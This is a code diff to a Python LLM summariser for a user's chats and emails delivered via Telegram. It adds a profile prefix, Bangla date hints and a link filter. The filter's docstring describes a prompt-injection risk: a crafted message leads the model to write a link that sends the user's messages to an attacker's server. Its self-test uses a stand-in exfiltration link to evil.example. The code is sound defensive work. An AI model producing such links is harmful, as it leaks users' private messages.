@@ -2,6 +2,7 @@
 import logging
 import re
 from datetime import datetime
+from pathlib import Path
 
 from openai import OpenAI
 
@@ -9,6 +10,7 @@ from telegram_send import esc
 
 log = logging.getLogger("summarise")
 _client = None
+ABOUT_ME = Path(__file__).with_name("about_me.md")
 
 FORMAT = """FORMAT: Markdown, rendered in Telegram. Write normal text — do NOT backslash-escape anything yourself.
 Available: **bold**, *italic*, __underline__, ~~strike~~, ||spoiler||, `code`, [text](URL), "> " quote lines, "- " bullets.
@@ -35,6 +37,8 @@ QA_RULES = """Answer my question using only the records below (my messages, emai
 Lead with the direct answer in **bold**, then any detail. Cite each fact like *(WhatsApp · RUET CSE 22 B · 1 Dec)*
 and link the source with [open ↗](URL) when there is a link. If the records don't contain the answer,
 say so plainly. Keep it short.
+Group chats are terse and mix Bangla, Banglish and English: read "kal"/"kalke"/"কাল", "Sat-", "আগামী শনিবার" relative to
+that message's own date, and know student shorthand (CT = class test, lab final, viva).
 """ + FORMAT
 
 WEEKLY_RULES = """Write my weekly review for Telegram. Opener: one *italic* line on how the week went.
@@ -58,10 +62,20 @@ def pick(cfg, kind):
 
 
 def chat(cfg, kind, system, user):
+    # read every call so edits apply without a restart; first in the prompt so it stays a cacheable prefix
+    if ABOUT_ME.exists():
+        system = f"About me (use this to judge what matters to me):\n{ABOUT_ME.read_text().strip()}\n\n{system}"
     r = client().chat.completions.create(
         model=pick(cfg, kind), temperature=0.2,
         messages=[{"role": "system", "content": system}, {"role": "user", "content": user}])
-    return re.sub(r"<think>.*?</think>", "", r.choices[0].message.content or "", flags=re.S).strip()
+    out = re.sub(r"<think>.*?</think>", "", r.choices[0].message.content or "", flags=re.S).strip()
+    return safe_links(out, user)
+
+
+def safe_links(out, source):
+    """Keep only links whose URL was in the input. A crafted message could otherwise get the LLM to write
+    a link that smuggles your other messages to someone else's server when you tap it."""
+    return re.sub(r"\[([^\]\n]+)\]\(([^)\s]+)\)", lambda m: m[0] if m[2] in source else m[1], out)
 
 
 def line(it, n=400):
@@ -98,14 +112,24 @@ def briefing(cfg, items, checked, failures):
     return head + body + "\n\n" + footer(items, checked, failures)
 
 
-def answer(cfg, question, records):
-    if not records:
+def answer(cfg, question, recent, older=()):
+    if not recent and not older:
         return "🤷 *I found nothing about that in what I have stored.*"
+    # stable part first (records, oldest first), changing part last: keeps the prompt prefix cacheable
+    older = "\n\nOlder records that matched the question's words:\n" + "\n".join(line(r, 600) for r in older) if older else ""
     return chat(cfg, "qa_model", QA_RULES,
-                f"Today: {datetime.now().date()}\nQuestion: {question}\n\nRecords:\n" + "\n".join(line(r, 600) for r in records))
+                "Records from the last two weeks, oldest first:\n" + "\n".join(line(r, 600) for r in recent) + older
+                + f"\n\nToday: {datetime.now():%A %Y-%m-%d}\nQuestion: {question}")
 
 
 def weekly(cfg, items, upcoming):
     return chat(cfg, "weekly_model", WEEKLY_RULES,
-                f"Today: {datetime.now().date()}\nItems this week:\n" + "\n".join(line(i, 200) for i in items[-300:])
+                f"Today: {datetime.now():%A %Y-%m-%d}\nItems this week:\n" + "\n".join(line(i, 200) for i in items[-300:])
                 + "\n\nUpcoming deadlines:\n" + ("\n".join(line(u, 100) for u in upcoming) or "none"))
+
+
+if __name__ == "__main__":
+    src = "x | https://mail.google.com/mail/u/0/#all/1"
+    assert safe_links("[open ↗](https://mail.google.com/mail/u/0/#all/1)", src) == "[open ↗](https://mail.google.com/mail/u/0/#all/1)"
+    assert safe_links("[click](https://evil.example/?d=secret)", src) == "click"
+    print("summarise ok")
